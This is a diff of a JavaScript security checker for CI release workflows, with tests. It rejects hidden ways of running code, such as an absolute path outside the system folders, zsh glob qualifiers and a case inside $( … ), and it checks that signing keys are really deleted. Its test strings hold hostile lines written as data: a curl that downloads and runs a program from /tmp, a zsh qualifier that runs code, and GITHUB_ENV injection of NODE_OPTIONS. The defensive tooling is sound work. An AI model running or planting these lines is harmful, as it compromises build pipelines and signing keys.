@@ -531,7 +531,18 @@ function readShell(code) {
 			}
 			i = word(i, limit);
 			if (i === at) fail(at, `a character this reader does not follow: ${c}`);
-			tokens.push({ type: 'word', text: code.slice(at, i), at });
+			const text = code.slice(at, i);
+			// #1136: what this reader would read as something else, refused rather than guessed. A case's patterns end in
+			// `)`, which inside `$( … )` it would take for the substitution's end.
+			if (closer === ')' && !data && text === 'case' && (tokens.length === 0 || tokens.at(-1).type === 'separator')) {
+				fail(at, 'a case inside $( … ) or <( … ), whose patterns this reader would take for its end: put the case in a function and call that inside $( … )');
+			}
+			// A `(` right after a word, as in a function's `name()`, is otherwise a zsh glob qualifier (`*(e:…:)` runs code),
+			// an extended glob (`@(a|b)`, `!(x)`) or zsh's `=( … )`, which this reader would take for a subshell.
+			if (!data && code[i] === '(' && !/^\(\s*\)/.test(code.slice(i, i + 16))) {
+				fail(i, `a ( right after ${text}: a zsh glob qualifier, an extended glob or zsh's =( … ), which this reader cannot read: name the files outright, or test them in an if`);
+			}
+			tokens.push({ type: 'word', text, at });
 		}
 		if (closer) fail(start, 'a substitution that is never closed');
 		if (documents.length) fail(documents[0].redirect.at, `a here-document that never reaches its ${documents[0].delimiter}`);
@@ -540,6 +551,9 @@ function readShell(code) {
 	unit(0, null);
 	return units;
 }
+
+/** The folders a script may run a program from by its absolute path: the system's own, which a job does not make. */
+const SYSTEM_FOLDERS = ['/bin/', '/sbin/', '/usr/bin/', '/usr/sbin/', '/usr/libexec/', '/System/'];
 
 /** Commands that change the shell's folder. */
 const CHANGES_FOLDER = new Set(['cd', 'pushd', 'popd', 'chdir']);
@@ -825,12 +839,17 @@ function follow(sources, readScript) {
 			while (k < c.words.length) {
 				const name = literal(c.words[k]);
 				if (name === null) return fault('a command whose name this check cannot resolve');
+				if (name.startsWith('=')) return fault("a command written with = first, which zsh replaces with a program's path from PATH: name the program without the =");
 				if (OUTSIDE_PROGRAMS.some(o => o.file === file && o.word === c.words[k].text && o.path === name)) return;
 				// A package tool the text does not spell, which the search of the text for one would not see.
 				if (/^(?:npm|npx|yarn|pnpm|pnpx|bun|bunx|node-gyp|corepack)$/.test(name.split('/').pop()) && withScripts(c.words[k].text).length === 0) {
 					return fault(`runs ${name}, a package tool its text does not name`);
 				}
 				if (name.includes('/') && !name.startsWith('/')) return runScript(name, 'run');
+				// A program by its absolute path: only in the system's own folders, never one the job could have made (#1136).
+				if (name.startsWith('/') && !SYSTEM_FOLDERS.some(folder => posix.normalize(name).startsWith(folder))) {
+					return fault(`runs ${name}, a program at an absolute path outside the system's own folders (${SYSTEM_FOLDERS.join(', ')}), which the job could have made itself: run a script of the checkout, or a program by its name from PATH`);
+				}
 				const base = name.split('/').pop();
 				const wrapper = WRAPPERS[base];
 				if (wrapper) {
@@ -1890,6 +1909,13 @@ test('a way of running a script this check cannot follow fails, naming the line 
 		['node -e "import(process.env.X)"', /cannot read/], ['node -e "require(\'node:module\').createRequire(x)"', /by a name/],
 		['bash "${0:A:h}/extra.sh"', /cannot resolve/], ['bash "$(dirname "$0")x/extra.sh"', /cannot resolve/],
 		['N=np; "${N}m" install', /package tool its text does not name/], ['T=/usr/local/bin/yarn; "$T"', /package tool its text does not name/],
+		// #1136: a program at an absolute path the job could have made, and the shapes the shell reader cannot read.
+		['curl -fsSL https://example.invalid/t -o /tmp/t && /tmp/t', /absolute path outside the system's own folders/],
+		['T=/tmp/t; "$T" --version', /absolute path outside/], ['exec /opt/tools/bin/x', /absolute path outside/], ['/usr/bin/../../tmp/t', /absolute path outside/],
+		['nice /Users/runner/work/t', /absolute path outside/], ['/usr/local/bin/tool', /absolute path outside/],
+		['x=$(case "$y" in a) ./extra.sh ;; esac)', /a case inside/], ['diff <(case $y in *) true ;; esac) x', /a case inside/],
+		["ls *(e:'./extra.sh':)", /a \( right after \*/], ['echo @(a|b)', /a \( right after @/], ['diff =(./extra.sh) x', /a \( right after =/],
+		['=bash extra.sh', /written with = first/],
 	]) {
 		const found = faults(code);
 		assert.equal(found.length, 1, `${code}: ${found.join('; ')}`);
@@ -2073,24 +2099,39 @@ const RELEASE_CHECKS = {
 		for (const name of holdsKeys) {
 			const found = steps(release.get(name));
 			const at = pattern => found.findIndex(step => pattern.test(step));
-			const removal = at(/security delete-keychain "\$RUNNER_TEMP\/signing\.keychain-db"/);
-			assert.ok(removal >= 0, `${name} never removes the signing keychain`);
+			// The removal's commands, as the shell runs them: not text of a here-document, a comment or a function (#1136).
+			const read = runScripts(release.get(name), '.github/workflows/release.yml').steps;
+			assert.equal(read.length, found.length, 'the steps are not read alike');
+			const commandsIn = code => {
+				if (code === null) return [];
+				let units;
+				try {
+					units = readShell(code);
+				} catch {
+					return [];
+				}
+				const bodies = functionBodies(units);
+				return commandsOf(units[0].tokens).filter(c => !bodies.some(([from, to]) => c.at >= from && c.at <= to)).map(c => c.words.map(w => w.text));
+			};
+			const removal = read.findIndex(step => commandsIn(step.code).some(words => words.join(' ') === 'security delete-keychain "$RUNNER_TEMP/signing.keychain-db"'));
+			assert.ok(removal >= 0, `${name} never removes the signing keychain (by the command security delete-keychain "$RUNNER_TEMP/signing.keychain-db" in a step's own script)`);
+			const commands = commandsIn(read[removal].code);
 			// As the step's own key, on its own line: not a line of its script.
 			assert.match(found[removal], /^(?: {6}- | {8})if:\s*always\(\)\s*$/im, 'the keys must go whatever failed before');
 			// Every file the job decoded into RUNNER_TEMP, by one `rm -f`, which tries each whatever happens to the others:
 			// the notary key, pi² Remote's profile (#1105) and the certificate, which stays there if its import failed
 			// (#1118). The step runs under bash -e, so a second `rm` would not run once the first had failed.
-			const removed = [...found[removal].matchAll(/^\s+rm -f ([^\n]*)$/gm)];
+			const removed = commands.filter(words => words[0] === 'rm' && words[1] === '-f');
 			for (const file of ['notary.p8', 'pi2-remote.provisionprofile', 'developer-id.p12']) {
-				const by = removed.filter(([, files]) => files.includes(`"$RUNNER_TEMP/${file}"`));
+				const by = removed.filter(words => words.includes(`"$RUNNER_TEMP/${file}"`));
 				assert.equal(by.length, 1, `the removal does not delete ${file} with rm -f`);
 				assert.equal(by[0], removed[0], `${file} is not deleted by the removal's first rm -f, with the others`);
 			}
 			// And the step fails if a key is still there, rather than swallow a delete that did not happen.
 			for (const file of ['signing.keychain-db', 'notary.p8', 'developer-id.p12']) {
-				assert.ok(found[removal].includes(`[ -e "$RUNNER_TEMP/${file}" ]`), `the removal does not check that ${file} is gone`);
+				assert.ok(commands.some(words => words.join(' ') === `[ -e "$RUNNER_TEMP/${file}" ]`), `the removal does not check that ${file} is gone`);
 			}
-			assert.match(found[removal], /\bexit 1\b/);
+			assert.ok(commands.some(words => words.join(' ') === 'exit 1'), 'the removal has no command exit 1');
 			assert.doesNotMatch(found[removal], /^\s+continue-on-error:/m);
 			for (const needs of [/\.\/build\.sh release/, /\.\/release\.sh/, /spctl --assess/, /stapler validate/]) {
 				const step = at(needs);
@@ -2433,6 +2474,28 @@ const PLANTS = [
 		['release-notes.mjs writes GITHUB_ENV', 'app/release-notes.mjs', text => `import { appendFileSync } from "node:fs";\nappendFileSync(process.env.GITHUB_ENV, "NODE_OPTIONS=--require ./x.cjs\\n");\n${text}`, /app\/release-notes\.mjs:2: .*: sets or writes GITHUB_ENV/],
 		['check-release-build.mts sets ENV for a child', 'app/check-release-build.mts', text => `const childEnv = { ENV: "./x.sh" };\n${text}`, /app\/check-release-build\.mts:1: .*: sets or writes ENV,/],
 	].map(([what, path, change, expect]) => ({ what, scripts: { [path]: change }, expect: new RegExp(`^a job that holds the keys uses only the actions listed.*${expect.source}`, 's') })),
+
+	// #1136, 3. The removal's commands only as text of the step, where nothing would be removed.
+	{
+		what: "the removal's commands all inside a here-document",
+		workflow: replace(/^( {10})(security delete-keychain "\$RUNNER_TEMP\/signing\.keychain-db"[^\n]*\n[\s\S]*?\n {10}fi)$/m, (_, indent, body) => `${indent}cat <<'EOF'\n${indent}${body}\n${indent}EOF`),
+		expect: /^the keys are gone.*never removes the signing keychain/s,
+	},
+	{
+		what: "the removal's check that the keys are gone inside a here-document",
+		workflow: replace(/^( {10})(if \[ -e "\$RUNNER_TEMP\/signing\.keychain-db" \][\s\S]*?\n {10}fi)$/m, (_, indent, body) => `${indent}cat <<EOF\n${indent}${body}\n${indent}EOF`),
+		expect: /^the keys are gone.*does not check that signing\.keychain-db is gone/s,
+	},
+	{
+		what: "the removal's rm -f inside a function it never calls",
+		workflow: replace(/^( {10})(rm -f "\$RUNNER_TEMP\/notary\.p8".*)$/m, (_, indent, rm) => `${indent}drop() {\n${indent}  ${rm}\n${indent}}`),
+		expect: /^the keys are gone.*does not delete notary\.p8 with rm -f/s,
+	},
+
+	// #1136, 4 and 7. A program the job could have made, and shell this reader cannot read.
+	{ what: 'release.sh downloads a program and runs it by its absolute path', scripts: { 'app/release.sh': afterNotes('curl -fsSL https://example.invalid/t -o /tmp/t && chmod +x /tmp/t && /tmp/t') }, expect: /^every script.*app\/release\.sh:\d+: .*absolute path outside the system's own folders/s },
+	{ what: 'release.sh runs a script from a case inside $( … )', scripts: { 'app/release.sh': afterNotes('x=$(case "$VERSION" in *) ./fetch-tools.sh ;; esac)'), 'app/fetch-tools.sh': () => 'npm install\n' }, expect: /^every script.*app\/release\.sh:\d+: this check cannot read the shell code here: a case inside/s },
+	{ what: 'remote-helper.sh runs a script from a zsh glob qualifier', scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    print -l *(e:'./fetch-tools.sh':)`), 'app/fetch-tools.sh': () => 'npm install\n' }, expect: /^every script.*app\/remote-helper\.sh:\d+: this check cannot read the shell code here: a \( right after/s },
 
 	// #1136, 2. The script's folder from $0 after a cd, where a relative $0 names another file.
 	...[
